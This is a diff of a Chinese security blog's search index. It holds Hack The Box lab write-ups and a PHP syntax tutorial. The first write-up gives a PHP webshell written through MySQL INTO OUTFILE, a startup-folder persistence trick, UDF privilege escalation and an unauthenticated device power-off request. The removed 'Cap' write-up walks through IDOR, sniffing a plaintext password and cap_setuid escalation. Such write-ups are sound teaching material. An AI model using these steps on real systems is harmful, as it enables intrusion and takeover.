+curl -s http://10.129.223.240:8443/api/statuscurl -s http://10.129.223.240:8443/api/devicescurl -s -X POST http://10.129.223.240:8443/api/scanner/power -H &#x27;Content-Type: application/json&#x27; -d &#x27;&#123;&quot;powered&quot;:false&#125;&#x27;
+
+很多自研服务的鉴权是「页面级」而不是「接口级」：登录页做了校验，但 API 路由忘了加中间件。本题的 /api/scanner/power 就是带着 cookie 就能直接调的，而它控制的是物理设备的电源——这种「控制面接口无鉴权」是设备管理类系统里最典型的缺陷。
+⑥ 记住这类系统的思路：拿到控制权之后不要只想着「读数据」，要想「我能让它做什么异常的事」。关电源、改配置、发指令——把正常业务流程打断，往往是通往下一层的最短路径。
+3306 &#x2F; 33060&#x2F;tcp — MySQL本题 MySQL 只监听 127.0.0.1:3306，从外部打不到。但扫到了 0.0.0.0:33060（MySQL X Protocol，8.0 起的新协议，默认监听全网卡），这个端口常被忽视——它和 3306 用同一套账户，只是传输协议不同。
+shell 内碰到本地 3306 的标准动作：
+# 先确认能不能连（通常需要密码，但有时是空/默认）mysql -u root -pmysql -u root            # 空密码试一下
+
+拿到凭据（本题是从 C:\ProgramData\HTB Airways\refresh-dates.bat 里读出来的明文）之后，先做三件事，别急着上 UDF：
+select version(), user(), @@secure_file_priv, @@plugin_dir, @@datadir;show grants for current_user();
+
+@@secure_file_priv 为 NULL 表示不能 LOAD_FILE&#x2F;INTO OUTFILE——很多人到这里就放弃了，以为没戏。但 NULL 只约束文件读写，不约束 UDF，后者走的是 LoadLibrary，是完全独立的通道。这是本题最值得记住的一点。
+如果 MySQL 版本老、或者 secure_file_priv 指向一个可写目录，还有一条更简单的：
+select &#x27;&lt;?php system($_GET[0]); ?&gt;&#x27; into outfile &#x27;C:\\inetpub\\wwwroot\\s.php&#x27;;
+
+以及可写的启动项（需要 FILE 权限）：
+select 0x... into dumpfile &#x27;C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\a.bat&#x27;;
+
+UDF 提权的三个前提，缺一不可，按顺序验：
+
+服务身份是不是 SYSTEM&#x2F;Administrator → sc qc MySQL80 看 SERVICE_START_NAME
+plugin_dir 是否可写 → icacls C:\MySQL\lib\plugin
+当前 SQL 用户是否有 CREATE + FILE + SUPER → show grants
+
+三条都满足，CREATE FUNCTION ... SONAME 就直接在 mysqld 进程里跑代码，进程是 SYSTEM，代码就是 SYSTEM。本题的完整过程见第 6 章。
+
+如果只开了 33060 而 3306 没开，可以用 MySQL Shell（mysqlsh）或 mysqlx 客户端连：mysqlsh --mysqlx -h &lt;ip&gt; -P 33060 -u root。这也是为什么扫全端口很重要。
+
+一张「先打哪个」的决策流端口都扫出来之后，不要按端口号顺序走，按成功率走：
+有新凭据？ ├─ 是 → 先测 WinRM(5985) → 再测 SMB(445) → 再测 RDP(3389) │         快、静、无 GUI 依赖，按这个顺序 └─ 否 → 有 Web 服务？           ├─ 是 → 打 Web（自研服务优先，目录爆破 + 接口鉴权测试）           └─ 否 → 只能靠匿名协议：RPC 枚举、SMB 空会话、SNMP、LDAP                    Web 上拿到凭据 → 回到「有新凭据」分支有桌面（RDP）→ 枚举本地配置（ProgramData / 服务 / 计划任务）→ 提权
+
+三条经验：
+
+凭据到手后，协议按「WinRM → SMB → RDP」的顺序试。前两个能跑命令，第三个只能看桌面；但本题反过来——因为账户权限不够，前两个全挂，RDP 反而成了唯一入口。所以「挂了不代表凭据错」，一定要交叉验证。
+filtered 的端口是明确信号，不是障碍。它告诉你「这条路被堵死了」，省下你去试 wmiexec&#x2F;psexec 的半小时。
+自研 HTTP 服务永远先打。IIS&#x2F;nginx 有成熟基线，自研服务没有——鉴权、CORS、错误处理、接口权限，每一处都可能是入口。
+
+]]></content>
+      <tags>
+        <tag>HTB</tag>
+        <tag>渗透测试</tag>
+        <tag>提权</tag>
+        <tag>MySQL</tag>
+        <tag>kiosk</tag>
+        <tag>UDF</tag>
+        <tag>Windows</tag>
+        <tag>设备管理</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>[NPUCTF2020]ReadlezPHP,反序列化漏洞</title>
     <url>/2026/05/16/NPUCTF2020-ReadlezPHP-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E/</url>
     <content><![CDATA[进入题目，查看网页源码
@@ -2091,6 +3329,279 @@ POST + name=ikun
       <tags>
         <tag>解题wp</tag>
         <tag>信息泄露</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>PHP语法</title>
+    <url>/2026/04/04/PHP%E8%AF%AD%E6%B3%95/</url>
+    <content><![CDATA[一.PHP中的注释// 或 # 单行注释/*    多行注释*//**    文档注释*/
+二.PHP中变量作用域全局变量
+全局变量是在函数外部定义的变量，可以在任何地方访问。
+
+局部变量
+局部变量是在函数内部定义的变量，只能在函数内部访问。
+
+global 关键字
+global 关键字用于在函数内部访问全局变量，变量前加上global为全局变量。
+
+static 关键字
+static 关键字用于在函数内部定义的变量，变量前加上static为静态变量。
+
+function test() &#123;    static $count = 0;    $count++;    echo $count;# 每次使用static变量，都会保留上次的值# 注意：该变量是函数的局部变量&#125;
+三.PHP中EOFPHP EOF(heredoc)是一种在命令行shell（如sh、csh、ksh、bash、PowerShell和zsh）和程序语言（像Perl、PHP、Python和Ruby）里定义一个字符串的方法。
+必须后接分号，否则编译通不过。
+EOF 可以用任意其它字符代替，只需保证结束标识与开始标识一致。
+EOF 可以在字符串内部嵌套EOF
+结束标识必须顶格独自占一行(即必须从行首开始，前后不能衔接任何空白和字符)。
+开始标识可以不带引号或带单双引号，不带引号与带双引号效果一致，解释内嵌的变量和转义符号，带单引号则不解释内嵌的变量和转义符号。
+
+&lt;?phpecho &lt;&lt;&lt;EOF        &lt;h1&gt;第一个标题&lt;/h1&gt;        &lt;p&gt;第一个段落。&lt;/p&gt;EOF;// 结束需要独立一行且前后不能空格?&gt;
+四.PHP中常量常量的特征
+不变性: 常量一旦定义，其值不能改变
+全局作用域: 常量在定义后，可以在整个脚本的任何地方使用，无需使用 global 关键字。
+数据类型: 常量的值可以是标量数据类型（如布尔值、整数、浮点数、字符串）或数组（PHP 7 及以上版本）。
+区分大小写: 常量名称默认是区分大小写的。如果需要定义大小写不敏感的常量，可以在 define() 函数的第三个参数设置为 true。
+常量名不需要加 $ 修饰符。
+
+定义常量define(’常量名‘, 常量值，true(可选属性,不区分大小写));
+const 常量名 = 常量值;
+预定义常量PHP 提供了一些预定义常量，可以在脚本中直接使用。这些常量通常用于获取 PHP 的配置信息、版本信息等。常见的预定义常量有：
+PHP_VERSION当前 PHP 解析器的版本。
+PHP_OS：服务器的操作系统。
+PHP_INT_MAX：最大的整数值。
+E_ERROR、E_WARNING、E_PARSE 等：错误报告级别。
+
+实例echo PHP_VERSION;（当前 PHP 解析器的版本）echo PHP_OS;（输出服务器的操作系统）echo PHP_INT_MAX;（输出最大的整数值）
+五.字符串字符串的特征
+字符串可以包含任意字符，包括空格、制表符、换行符等字符。
+
+实例$str = &#x27;hello world&#x27;;echo $str;（输出 hello world）
+strpos()函数
+strpos() 函数用于在字符串内查找一个字符或一段指定的文本。如果在字符串中找到匹配，该函数会返回第一个匹配的字符位置。如果未找到匹配，则返回 FALSE。
+
+&lt;?phpecho strpos(&quot;Hello world!&quot;,&quot;world&quot;);?&gt;# 输出：6
+运算符递增&#x2F;递减运算符
+
+
+运算符
+名称
+描述
+
+
+
+x++
+后递增
+x+1再返回x
+
+
+++x
+预递增
+先返回x再+1
+
+
+x–
+后递减
+x-1再返回x
+
+
+–x
+预递减
+先返回x再-1
+
+
+比较运算符
+
+
+运算符
+名称
+描述
+
+
+
+x&#x3D;&#x3D;&#x3D;y
+完全等于
+值和类型都相
+
+
+x&#x3D;&#x3D;y
+等于
+值相等
+
+
+x!&#x3D;&#x3D;y
+不绝对等于
+值或类型不相等
+
+
+x!&#x3D;y
+不等于
+值不相等
+
+
+x&lt;&gt;y
+不等于
+值不相等
+
+
+三目运算符expr1 ? expr2 : expr3
+如果 expr1 为 TRUE，则返回 expr2；否则返回 expr3。
+
+实例$username = isset($_GET[&#x27;user&#x27;]) ? $_GET[&#x27;user&#x27;] : &#x27;nobody&#x27;;echo $username;# 如果 $_GET[&#x27;user&#x27;] 不存在返回 &#x27;nobody&#x27;，否则返回 $_GET[&#x27;user&#x27;] 的值
+组合比较符组合比较符也称之为太空船操作符，符号为 &lt;&#x3D;&gt;。组合比较运算符可以轻松实现两个变量的比较，当然不仅限于数值类数据的比较。实例&lt;?php// 整型echo 1 &lt;=&gt; 1; // 输出0echo 1 &lt;=&gt; 2; // 输出-1echo 2 &lt;=&gt; 1; // 输出1 // 浮点型echo 1.5 &lt;=&gt; 1.5; // 输出0echo 1.5 &lt;=&gt; 2.5; // 输出-1echo 2.5 &lt;=&gt; 1.5; // 输出1  // 字符串echo &quot;a&quot; &lt;=&gt; &quot;a&quot;; // 输出0echo &quot;a&quot; &lt;=&gt; &quot;b&quot;; // 输出-1echo &quot;b&quot; &lt;=&gt; &quot;a&quot;; // 输出1?&gt;
+switch语句基本结构&lt;?phpswitch (expression) &#123;    case value1:        // 代码块1        break;    case value2:        // 代码块2        break;    // 更多的 case 语句    default:        // 如果没有匹配的值&#125;?&gt;
+
+expression 是要被比较的表达式。case value: 是可能的值，如果 expression 的值等于某个 case 的值，就执行相应的代码块。break; 用于终止 switch 语句，防止继续执行下一个 case。default: 是可选的，用于指定当没有匹配的 case 时执行的代码块。
+
+数组的排序函数
+sort()：对数组进行升序排序。
+rsort()：对数组进行降序排序。
+asort()：根据关联数组的值对数组进行升序排序。
+arsort()：根据关联数组的值对数组进行降序排序。
+ksort()：根据关联数组的键对数组进行升序排序。
+krsort()：根据关联数组的键对数组进行降序排序。
+
+PHP的超级全局变量超级全局变量列表：
+$_REQUEST：包含所有请求参数的数组。
+$_GET：包含所有 GET 请求参数的数组。
+$_POST：包含所有 POST 请求参数的数组。
+$_COOKIE：包含所有 COOKIE 请求参数的数组。
+$_SESSION：包含所有 SESSION 请求参数的数组。
+$_SERVER：包含所有 SERVER 请求参数的数组。
+
+$_SERVER全局变量中的重要元素：
+
+
+元素
+描述
+
+
+
+$_SERVER[‘PHP_SELF’]
+当前脚本的路径
+
+
+$_SERVER[‘SERVER_NAME’]
+服务器名称
+
+
+$_SERVER[‘SERVER_PORT’]
+服务器端口
+
+
+$_SERVER[‘REQUEST_METHOD’]
+请求方法
+
+
+$_SERVER[‘REQUEST_URI’]
+请求 URI
+
+
+$_SERVER[‘REMOTE_ADDR’]
+客户端 IP 地址
+
+
+$_SERVER[‘HOST’]
+主机名
+
+
+while语句基本结构&lt;?phpwhile (条件) &#123;    要执行的代码&#125;?&gt;
+实例&lt;?php$i = 0;while ($i &lt; 5) &#123;    echo $i;    $i++;&#125;?&gt;
+另一种结构do&#123;    要执行的代码;&#125;while (条件);
+实例&lt;?php$i = 0;do&#123;    echo $i;    $i++;&#125;while ($i &lt; 5);?&gt;
+for语句基本结构&lt;?phpfor (初始化; 条件; 增量) &#123;    要执行的代码&#125;?&gt;
+实例&lt;?php$i = 0;for ($i = 0; $i &lt; 5; $i++) &#123;    echo $i;&#125;?&gt;
+foreach循环
+foreach循环用于遍历数组。
+
+基本结构&lt;?phpforeach (array as value)&#123;    要执行的代码&#125;# 关联数组foreach (array as key =&gt; value) &#123;    要执行的代码&#125;?&gt;
+实例&lt;?php$x=array(1=&gt;&quot;Google&quot;, 2=&gt;&quot;Runoob&quot;, 3=&gt;&quot;Taobao&quot;);foreach ($x as $key =&gt; $value)&#123;    echo &quot;key  为 &quot; . $key . &quot;，对应的 value 为 &quot;. $value . PHP_EOL;&#125;?&gt;
+
+PHP函数中的魔法变量FILE
+__FILE__魔法变量用于获取当前脚本的路径。
+
+LINE
+__LINE__魔法变量用于获取当前脚本的行号。
+
+NAMESPACE
+__NAMESPACE__魔法变量用于获取当前命名空间。
+
+CLASS
+__CLASS__魔法变量用于获取当前类的名称。
+
+METHOD
+__METHOD__魔法变量用于获取当前方法的名称。
+
+FUNCTION
+__FUNCTION__魔法变量用于获取当前函数的名称。
+
+DIR
+__DIR__魔法变量用于获取当前脚本所在目录。
+
+类和面向对象类的定义格式&lt;?phpclass phpClass &#123;  var $var1;  var $var2 = &quot;constant string&quot;;    function myfunc ($arg1, $arg2) &#123;     [..]  &#125;  [..]&#125;?&gt;
+
+使用 class 关键字后加上类名定义。
+类名后的一对大括号({})内可以定义变量和方法。
+类的变量使用 var 来声明, 变量也可以初始化值。
+函数定义类似 PHP 函数的定义，但函数只能通过该类及其实例化的对象访问。
+
+实例&lt;?phpclass Site &#123;  /* 成员变量 */  var $url;  var $title;    /* 成员函数 */  function setUrl($par)&#123;     $this-&gt;url = $par;  &#125;    function getUrl()&#123;     echo $this-&gt;url . PHP_EOL;  &#125;    function setTitle($par)&#123;     $this-&gt;title = $par;  &#125;    function getTitle()&#123;     echo $this-&gt;title . PHP_EOL;  &#125;&#125;# this 关键字用于在类内部访问当前对象的属性和方法，$this-&gt;当前对象的属性名。?&gt;
+调用函数&lt;?php$site = new Site();$site-&gt;setUrl(&quot;www.baidu.com&quot;);$site-&gt;getUrl();$site-&gt;setTitle(&quot;百度&quot;);$site-&gt;getTitle();?&gt;
+构造函数
+构造函数是一种特殊的方法。主要用来在创建对象时初始化对象， 即为对象成员变量赋初始值，在创建对象的语句中与 new 运算符一起使用。
+
+实例function __construct( $par1, $par2 ) &#123;   $this-&gt;url = $par1;   $this-&gt;title = $par2;&#125;$runoob = new Site(&#x27;www.runoob.com&#x27;, &#x27;菜鸟教程&#x27;);$runoob-&gt;getUrl();$runoob-&gt;getTitle();# 可以在构造函数中初始化对象成员变量赋初始值，不需要再调用 setTitle 和 setUrl 方法了
+析构函数
+析构函数是一种特殊的方法。主要用来在对象被销毁时执行一些清理工作。析构函数(destructor) 与构造函数相反，当对象结束其生命周期时（例如对象所在的函数已调用完毕），系统自动执行析构函数。
+
+实例&lt;?phpclass MyDestructableClass &#123;   function __construct() &#123;       print &quot;构造函数\n&quot;;       $this-&gt;name = &quot;MyDestructableClass&quot;;   &#125;   function __destruct() &#123;       print &quot;销毁 &quot; . $this-&gt;name . &quot;\n&quot;;   &#125;&#125;$obj = new MyDestructableClass();?&gt;
+输出结果：构造函数销毁 MyDestructableClass
+继承PHP 使用关键字 extends 来继承一个类，PHP 不支持多继承，格式如下：class Child extends Parent &#123;   // 代码部分&#125;
+实例&lt;?php // 子类扩展站点类别class Child_Site extends Site &#123;   var $category;    function setCate($par)&#123;        $this-&gt;category = $par;    &#125;      function getCate()&#123;        echo $this-&gt;category . PHP_EOL;    &#125;&#125;#Child_Site 类继承了 Site 类，并扩展了功能?&gt;
+方法重写
+如果从父类继承的方法不能满足子类的需求，可以对其进行改写，这个过程叫方法的覆盖（override），也称为方法的重写。
+
+function getUrl() &#123;   echo $this-&gt;url . PHP_EOL;   return $this-&gt;url;&#125;   function getTitle()&#123;   echo $this-&gt;title . PHP_EOL;   return $this-&gt;title;&#125;
+方法的访问控制
+
+
+方法
+访问控制
+描述
+
+
+
+public
+公共
+所有对象都可以访问
+
+
+protected
+受保护
+子类和父类可以访问
+
+
+private
+私有
+只有当前类可以访问
+
+
+&lt;?php/** * Define MyClass */class MyClass&#123;    public $public = &#x27;Public&#x27;;    protected $protected = &#x27;Protected&#x27;;    private $private = &#x27;Private&#x27;;    function printHello()    &#123;        echo $this-&gt;public;        echo $this-&gt;protected;        echo $this-&gt;private;    &#125;&#125;$obj = new MyClass();echo $obj-&gt;public; // 这行能被正常执行echo $obj-&gt;protected; // 这行会产生一个致命错误echo $obj-&gt;private; // 这行也会产生一个致命错误$obj-&gt;printHello(); // 输出 Public、Protected 和 Private?&gt;
+
+
+
+
+
+
+
+
+
+
+
+
+
+]]></content>
+      <tags>
+        <tag>PHP</tag>
       </tags>
   </entry>
   <entry>
@@ -2508,1065 +4019,6 @@ cookiecookie是一种小文本文件，用于存储用户信息，例如用户�
       </tags>
   </entry>
   <entry>
-    <title>HTB Cap：IDOR 抓包泄露凭据 + cap_setuid 提权</title>
-    <url>/2026/11/30/HTB-Cap-IDOR%E6%8A%93%E5%8C%85%E6%B3%84%E9%9C%B2%E5%87%AD%E6%8D%AE%E5%88%B0cap_setuid%E6%8F%90%E6%9D%83/</url>
-    <content><![CDATA[
-0. 攻击链全貌21/tcp  vsftpd 3.0.3          ← 无 chroot，能逛全盘22/tcp  OpenSSH 8.2p180/tcp  Gunicorn (Flask)      ← Security Dashboard  └─ /capture 触发 5 秒抓包，302 到 /data/&#123;id&#125;        └─ /download/&#123;id&#125; 无归属校验（IDOR）              └─ id=0 是固化的历史快照，2021-05-14 的 FTP 会话                    └─ Wireshark 过滤 ftp，帧 40 读出 nathan:Buck3tH4TF0RM3!                          ├─ FTP 登入 → get user.txt        ← user flag                          └─ 同口令 SSH 登入 → getcap -r /                                └─ python3.8 = cap_setuid                                      └─ os.setuid(0) → root.txt   ← root flag
-
-
-1. 信息收集1.1 全端口扫描nmap -sC -sV -p- --min-rate 2000 10.129.222.161 -oN allports.txt
-
-21/tcp open  ftp     vsftpd 3.0.322/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.280/tcp open  http    Gunicorn|_http-title: Security Dashboard
-
-这里有个坑：靶机刚启动时有约 15 秒不可达窗口（ping 丢包、80 时通时不通）。别把它当成网络问题去反复调 VPN，等一会儿再扫。
-1.2 版本信息解读
-
-
-服务
-版本
-判断
-
-
-
-vsftpd
-3.0.3
-不是 2.3.4，没有笑脸后门。但要单独测匿名登录和无 chroot
-
-
-OpenSSH
-8.2p1 Ubuntu
-Ubuntu 20.04 标配，无已知可直接打的洞。但有口令就能进
-
-
-Gunicorn
-—
-Python Flask 应用，重点打这里
-
-
-1.3 Web 首页：先摸清菜单浏览器打开：
-http://10.129.222.161/
-
-Gunicorn 提供的 Bootstrap dashboard，标题 Security Dashboard，左侧三个菜单：
-
-
-
-菜单
-路径
-干什么
-
-
-
-Security Snapshot (5 Second PCAP + Analysis)
-/capture
-抓 5 秒包，然后 302 到 /data/{id}
-
-
-IP Config
-/ip
-回显 ip a
-
-
-Network Status
-/netstat
-回显 netstat
-
-
-这三个功能里，只有 /capture 值得深挖——因为它落盘文件，而文件通常用自增 id 命名。
-
-一个容易自己给自己挖坑的点：Flask 的路由是显式注册的（@app.route(&#39;/&#39;)），不是 nginx 那种”按目录找 index.html”的静态服务器。所以手动在地址栏后面加 /index.html 会拿到 404，那不是站点有问题，是你把静态服务器的经验套到动态路由上了。
-
-
-2. IDOR：把别人的抓包下下来2.1 点一次 Security Snapshot，看它跳到哪点左侧第一个菜单 Security Snapshot (5 Second PCAP + Analysis)，页面等 5 秒左右，然后地址栏自己变成了：
-http://10.129.222.161/data/1
-
-这个 1 是重点——它是”第 2 个”快照（编号从 0 开始）。也就是说服务器上至少有 id=0 这一份，而我从没点过第一次。
-/data/{id} 这个页面上有刚才那次抓包的摘要（总包数、协议分布），也给了原始文件的下载入口：
-http://10.129.222.161/download/&#123;id&#125;
-
-页面只让你看当前这一个 id，但 URL 里的数字是可以自己改的。 这就是后面所有事情的起点。
-2.2 手动枚举 id下载文件：看谁能下、谁有多大
-
-
-地址栏
-存下的文件名
-大小
-判断
-
-
-
-/download/0
-0.pcap
-9.7 KB
-✅ 唯一有实质内容的
-
-
-/download/1
-1.pcap
-24 B
-❌ 空包（只有 pcap 全局头，一个包都没抓到）
-
-
-/download/2
-2.pcap
-883 B
-❌ 只抓到了我自己访问 /capture 的那几个请求
-
-
-/download/3
-3.pcap
-975 B
-❌ 同上
-
-
-/download/4
-4.pcap
-约 1 KB
-❌ 同上
-
-
-判定逻辑，三条就够：
-
-id 是自增的，每点一次 /capture 就多一个文件。所以”能下几个”取决于你点了多少次，不是固定的——1 以后的全是我自己制造出来的。
-编号最小 + 文件最大 &#x3D; 出题人埋的线索。id=0 是 9.7 KB，id=1 只有 24 字节，差了 400 倍，根本不用犹豫。
-24 字节是 pcap 的理论最小值——只有 24 字节全局头，incl_len 一个都没有。看到这个大小就知道是空文件，不用打开。
-
-2.3 确认 id&#x3D;0 是固化的 fixture0.pcap 有个特点值得验证：它不是这次抓的。
-隔了一段时间再访问一次 /download/0，浏览器又存了一个 0 (1).pcap。两个文件做哈希：
-ebc07d9488a2a6fed5465bd7e45b85646a5b18e3e336122769b3b2b7baca9b0e  0.pcapebc07d9488a2a6fed5465bd7e45b85646a5b18e3e336122769b3b2b7baca9b0e  0 (1).pcap
-
-一字不差。 说明 id=0 是打包镜像时就放进去的固定文件，不是运行时生成的——出题人故意留了一份”历史泄露”让人捡。
-这就是 IDOR 的教科书形态：/download/{id} 只按数字取文件，不校验这个文件属不属于当前会话、不要求登录。任何人只要猜到数字，就能下载别人的抓包。
-
-这里再回到”为什么能一路点到 id&#x3D;0”：因为下载接口不校验归属。如果它做了归属检查，我改数字只会拿到 403；正是因为它无条件按数字取文件，id=0 这份”别人（2021 年那次会话）的抓包”才会落到我手里。
-
-
-3. 分析 pcap：从 72 个包里捞出凭据3.1 双击 0.pcap，先看协议分布0.pcap 直接双击，系统默认关联到 Wireshark。打开后先别急着滚动找密码，先看这份包里到底有什么协议：
-统计 → 协议分级   (Statistics → Protocol Hierarchy)
-
-Frame            72  ──────────────────────────────  Linux cooked capture    Internet Protocol Version 4      Transmission Control Protocol        HTTP        6 帧   4184 字节        FTP        25 帧   2017 字节   ← 25 帧 FTP，这就是信号
-
-这一步就是”怎么知道凭据在哪”的答案：看到 FTP 出现 25 次。FTP 是明文协议，USER &#x2F; PASS 命令本身就带着口令。看到明文认证协议，直接去翻它。
-反过来，如果这里全是 TLS，那就要换思路（TLS 解密、SSLKEYLOGFILE、RSA 私钥），不会去 strings。
-3.2 从ftp包里查找用户名和密码ctrl+F 输入 ftp，搜索：
-ftp
-
-回车。左边的 72 个包立刻只剩 25 个，全是 FTP 的请求和应答：一个个查看包的信息
-
-
-3.3 再顺手确认一遍：Follow TCP Stream帧列表上只能看到”哪一句”，想看”整段对话”——右键任意 FTP 包 → Follow → TCP Stream（跟随 → TCP 流）。
-弹出来的窗口是把整条 FTP 会话按时间顺序拼起来，左边红色是我发的，右边蓝色是服务器回的：
-220 (vsFTPd 3.0.3)USER nathan331 Please specify the password.PASS Buck3tH4TF0RM3!230 Login successful.SYST215 UNIX Type: L8
-
-这一步的价值不是”再看一遍密码”，而是确认上下文：
-
-
-
-看到什么
-说明什么
-
-
-
-220 (vsFTPd 3.0.3)
-对面的服务端版本，和 nmap 扫到的一致
-
-
-USER nathan → 331 → PASS ... → 230
-这是一次完整成功的登录，不是失败的尝试。所以这口令大概率还有效
-
-
-230 Login successful.
-关键分水岭。530 才是失败
-
-
-整段没有任何 AUTH TLS &#x2F; PROT P
-全程明文，所以 Wireshark 能直接读出密码
-
-
-顺带一个通用手法：任何明文协议（FTP &#x2F; Telnet &#x2F; HTTP Basic &#x2F; POP3 &#x2F; IMAP &#x2F; SMTP）都可以这样一条流看全。反过来，如果这条流里出现 AUTH TLS，后面的内容就是加密的，Follow Stream 也只会显示乱码。
-
-4. 凭据复用：FTP 和 SSH 登入4.1 FTP 登入拿 user.txtpcap 里读到的口令，第一件事是拿去试这台机器上开着的其他服务——21 端口就是 FTP，直接登。
-客户端用哪个都行：命令行 ftp 10.129.222.161，或者 FileZilla 填 10.129.222.161:21，用户 nathan、口令 Buck3tH4TF0RM3!。
-230 Login successful.pwd        →  257 &quot;/home/nathan&quot; is the current directoryls         →  -r--------  1 1001 1001  33 Nov 30 11:37 user.txtget user.txt  →  226 Transfer complete.
-
-为什么先试 FTP 而不是直接 SSH：因为这台机器上只有这两个服务，而 FTP 是明文、能 ls、能直接看到文件名。先用能”看”的服务摸清目录，再用能”进”的服务拿 shell，顺序上更省事。
-4.2 顺手测一下这个 vsftpd 的边界（很有教学价值）ftp&gt; cd /            # 成功！250 Directory successfully changed.ftp&gt; cd /etc         # 也成功！ftp&gt; get passwd      # 成功，1876 字节ftp&gt; get shadow      # 550 Failed to open file.ftp&gt; get /root/root.txt   # 550 Permission denied.
-
-这个 vsftpd 没有 chroot。从 root 侧读配置确认：
-listen=NOlisten_ipv6=YESanonymous_enable=NOlocal_enable=YES# ← 没有 chroot_local_user=YES，也没有 write_enable=YES
-
-vsftpd 默认不做 chroot，而 Ubuntu 官方 vsftpd.conf 默认是带 chroot_local_user=YES 的——这个配置被精简掉了。
-“能逛 ≠ 能读 ≠ 能写”，三层限制叠在一起：
-
-
-
-层
-限制
-本题表现
-
-
-
-协议层
-服务端编了哪些命令
-全给了（HELP 能看到 40 多个）
-
-
-配置层
-write_enable &#x2F; chroot_local_user
-只给读，没 chroot
-
-
-文件系统层
-Linux 权限位
-挡住 shadow &#x2F; root.txt
-
-
-实测的读写边界：
-
-
-
-路径
-权限
-FTP 能否读
-
-
-
-/etc/passwd
-644 root:root
-✅ 1876 字节
-
-
-/etc/vsftpd.conf
-644
-✅ 5850 字节
-
-
-/etc/crontab
-644
-✅ 1042 字节
-
-
-/etc/shadow
-640 root:shadow
-❌ 550
-
-
-/root/root.txt
-600 root
-❌ 550
-
-
-/var/log/auth.log
-640 syslog:adm
-❌ 550
-
-
-/home/nathan/user.txt
-400 nathan
-✅ 33 字节
-
-
-判据公式：
-FTP 能读 = 文件对「登录用户所在组或 other」有 r 位
-
-写操作全挂：
-ftp&gt; put /tmp/up.txt up.txt550 Permission denied.ftp&gt; quote SITE CHMOD 777 up.txt500 Unknown SITE command.
-
-原因是 write_enable=NO（vsftpd 编译默认值），所有 STOR&#x2F;DELE&#x2F;RNFR&#x2F;MKD 在协议层就被拒，根本走不到文件系统检查。
-
-这题的设计很聪明：留了”无 chroot”让你能 get /etc/passwd，制造”能读系统文件”的错觉；但 write_enable=NO 卡死了”传 cron 脚本提权”这条路，/etc/shadow 和 /root/ 被权限位挡住。能逛不等于能提权。
-
-4.3 同口令登 SSHsshpass -p &#x27;Buck3tH4TF0RM3!&#x27; ssh nathan@10.129.222.161
-
-# 登录成功nathan@cap:~$
-
-用户 flag：
-cat user.txt# cb8e2a0c5542110f1bf1d6f7dea485b4
-
-
-5. 提权：getcap 找到隐形的 SUID5.1 先走完”成本最低的七步”拿到 shell 后先优先尝试的查找的顺序：阶段 0（让shell持久化）：先确认是不是真 tty（不是就升级，否则 sudo 会误报）
-ttypython3 -c &#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;
-阶段 1：尝试查看一些关键信息
-实测结果：
-
-
-
-检查
-输出
-结论
-
-
-
-id
-uid=1001(nathan) gid=1001(nathan) groups=1001(nathan)
-❌ 一个特权组都没有
-
-
-sudo -l
-sudo: a password is required（Sudo 1.8.31）
-⚠️ 有 CVE-2021-3156 但要密码，成本高
-
-
-ls -la ~
-.bash_history -&gt; /dev/null、.viminfo -&gt; /dev/null
-❌ 出题人刻意屏蔽
-
-
-uname -a
-5.4.0-80-generic &#x2F; Ubuntu 20.04.2
-⚠️ 有内核 CVE，成本高
-
-
-head -1 /proc/kallsyms
-0000000000000000
-⚠️ kptr_restrict 生效，内核 exploit 前置条件缺
-
-
-find / -perm -4000
-全是 Ubuntu 默认 + snap 重复
-❌ 无异常
-
-
-crontab -l
-no crontab for nathan
-❌
-
-
-ss -tln
-只有 21&#x2F;22&#x2F;80&#x2F;53
-❌ 无内网服务
-
-
-.bash_history 被 root 做成指向 /dev/null 的软链，这是明确信号：不用在历史命令里浪费时间了。
-find -perm -4000 扫出 40 多个文件，实际只有 17 个不同的——后面全是 /snap/core18/xxxx/usr/bin/mount 这类 snap 包里的副本。
-find / -perm -4000 -type f 2&gt;/dev/null | grep -v &#x27;/snap/&#x27;
-
-5.2 关键一步：getcapgetcap -r / 2&gt;/dev/null
-
-/usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip     ← 唯一的异常/usr/bin/ping = cap_net_raw+ep                               ← Ubuntu 默认/usr/bin/traceroute6.iputils = cap_net_raw+ep                ← 默认/usr/bin/mtr-packet = cap_net_raw+ep                         ← 默认/usr/lib/.../gst-ptp-helper = cap_net_bind_service,cap_net_admin+ep   ← 默认
-
-判定方法是”功能匹配”：
-ping 要发原始包       → cap_net_raw 合理traceroute 要 raw     → cap_net_raw 合理mtr-packet 要 raw     → cap_net_raw 合理gst-ptp-helper 要绑时钟 → cap_net_bind_service 合理python3.8 要 setuid？  → 完全不合理 ← 这就是洞
-
-为什么必须写 2&gt;/dev/null：-r / 会钻进 /sys、/proc，那些文件不支持 xattr，实测会刷 3058 行 报错：
-Failed to get capabilities of file `/sys/kernel/security/integrity/evm/evm&#x27; (Operation not supported)...
-
-5.3 capability 是什么：把 root 切成 40 块传统 Unix 权限是全有或全无。痛点很明显：一个程序只想 bind 80 端口，你就得给它 root，于是它顺便也能改 /etc/shadow 了。
-Linux capability 把 root 特权切成 40 多个独立小块：
-
-
-
-capability
-能干什么
-危险度
-
-
-
-cap_setuid
-切到任意 uid，包括 0
-🔴 直接 root
-
-
-cap_setgid
-切到任意 gid
-🔴
-
-
-cap_dac_override
-无视文件读写执行权限位
-🔴 能读 shadow
-
-
-cap_chown &#x2F; cap_fowner
-改文件 owner &#x2F; 绕过改权限限制
-🔴
-
-
-cap_sys_admin
-挂载、命名空间
-🔴 万能
-
-
-cap_sys_ptrace
-ptrace 任意进程注入
-🔴
-
-
-cap_net_raw
-原始 socket（ping 用）
-🟢 通常无害
-
-
-cap_net_bind_service
-bind 1024 以下端口
-🟢
-
-
-cap_net_admin
-改网卡&#x2F;路由&#x2F;iptables
-🟠
-
-
-+eip 后缀的三组位：
-
-
-
-字母
-含义
-
-
-
-e（effective）
-执行时立即生效，程序不需要配合 ← 最关键
-
-
-i（inheritable）
-能通过 execve 传给子进程
-
-
-p（permitted）
-允许集合，进程可自己提到 effective
